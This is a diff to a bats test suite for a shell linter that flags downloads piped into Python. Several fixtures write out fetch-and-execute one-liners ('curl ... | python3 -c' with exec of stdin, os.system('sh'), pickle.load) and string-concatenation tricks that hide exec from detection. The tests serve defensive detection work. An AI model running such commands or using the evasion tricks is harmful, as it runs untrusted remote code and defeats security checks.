@@ -172,6 +172,49 @@ RUN curl -fsSL https://example.test/c | bash - && echo ok"
   [[ "$output" == *"c.sh:1: PIPE_PYTHON"* ]]
   [[ "$output" == *"d.sh:1: PIPE_PYTHON"* ]]
 }
+g3_neg() {
+  mk a.sh "curl -s https://example.test/x | python3 -c $1"
+  check
+  [ "$status" -eq 1 ]
+  [[ "$output" == *"a.sh:1: PIPE_PYTHON"* ]]
+}
+@test "G3 s1: comillas simples concatenadas 'sys.'stdin'.read()' falla" {
+  g3_neg "'import sys;exec(sys.'stdin'.read())'"
+}
+@test "G3 s1b: la concatenacion oculta la primitiva tras la comilla de cierre" {
+  g3_neg "'import sys;'\"ex\"'ec(sys.stdin.read())'"
+}
+@test "G3 s2: code.interact() lee y ejecuta stdin" {
+  g3_neg "'import code; code.interact()'"
+}
+@test "G3 s3: os.system hereda stdin" {
+  g3_neg "'import os; os.system(\"sh\")'"
+}
+@test "G3 s4: subprocess.run hereda stdin" {
+  g3_neg "'import subprocess; subprocess.run(\"bash\")'"
+}
+@test "G3 s5: pickle.load sobre stdin ejecuta codigo" {
+  g3_neg "'import pickle,sys; pickle.load(sys.stdin.buffer)'"
+}
+@test "G3 s6: pdb.set_trace() ejecuta lo leido" {
+  g3_neg "'import pdb; pdb.set_trace()'"
+}
+@test "G3 s7: acceso a stdin construido con vars() y concatenacion de cadenas" {
+  g3_neg "'import sys; s=sys; exec(vars(s)[\"std\"+\"in\"].read())'"
+}
+@test "G3 s8: os.execvp reemplaza el proceso y hereda stdin" {
+  g3_neg "'import os; os.execvp(\"sh\", [\"sh\"])'"
+}
+@test "G3 f1: la clave 'execution' leida con json.load no es una primitiva de ejecucion" {
+  mk a.sh "curl -s https://example.test/x | python3 -c 'import sys,json; print(json.load(sys.stdin)[\"execution\"])'"
+  check
+  [ "$status" -eq 0 ]
+}
+@test "G3 f2: la clave 'evaluated' leida con json.load no es una primitiva de ejecucion" {
+  mk a.sh "curl -s https://example.test/x | python3 -c 'import sys,json; print(json.load(sys.stdin)[\"evaluated\"])'"
+  check
+  [ "$status" -eq 0 ]
+}
 @test "G3: python - sin descarga delante no se reporta" {
   mk a.sh 'echo "{}" | python3 -'
   check
